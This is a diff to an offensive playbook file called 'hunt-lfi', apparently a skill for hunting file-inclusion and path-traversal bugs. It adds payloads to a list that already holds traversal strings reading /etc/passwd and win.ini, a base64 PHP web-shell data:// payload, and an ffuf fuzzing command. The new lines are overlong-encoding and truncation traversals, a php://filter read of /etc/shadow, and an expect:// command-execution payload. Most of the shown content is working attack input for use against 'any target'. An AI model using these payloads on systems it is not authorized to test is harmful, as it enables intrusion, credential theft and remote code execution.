@@ -1,7 +1,7 @@
 ---
 name: hunt-lfi
 description: Hunt Local File Inclusion (LFI), Remote File Inclusion (RFI), and Path Traversal — /etc/passwd read, log poisoning → RCE, PHP wrappers, zip:// and phar:// chains, directory traversal read/write/delete. Use when hunting file-include or path-traversal bugs on any target.
-sources: hackerone_public
+sources: hackerone_public, github
 ---
 
 # HUNT-LFI — Local File Inclusion / Path Traversal
@@ -77,6 +77,15 @@ ffuf -u "https://$TARGET/FUZZ" -w ~/wordlists/lfi-paths.txt -mc 200,301,302
 ?file=/etc/passwd%00                        # null byte (PHP < 5.3.4)
 ?file=....\/....\/....\/etc\/passwd         # mixed slash
 
+# UTF-8 overlong encoding
+?file=%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd
+
+# From an existing folder
+?file=scripts/../../../../../etc/passwd
+
+# Path truncation (PHP < 5.3, max 4096 chars)
+?file=a/../../../../../../../../../etc/passwd/././.[ADD_MORE]/././.
+
 # Windows basic
 ?file=..\\..\\..\\windows\\win.ini
 ?file=..%5C..%5C..%5Cwindows%5Cwin.ini
@@ -95,6 +104,12 @@ ffuf -u "https://$TARGET/FUZZ" -w ~/wordlists/lfi-paths.txt -mc 200,301,302
 
 # Data wrapper (if allow_url_include=On)
 ?file=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4=
+
+# zlib compression + base64
+?file=php://filter/zlib.deflate/convert.base64-encode/resource=/etc/shadow
+
+# expect wrapper (if expect extension loaded)
+?file=expect://ls
 ```
 
 ### Phase 4 — Log Poisoning → RCE
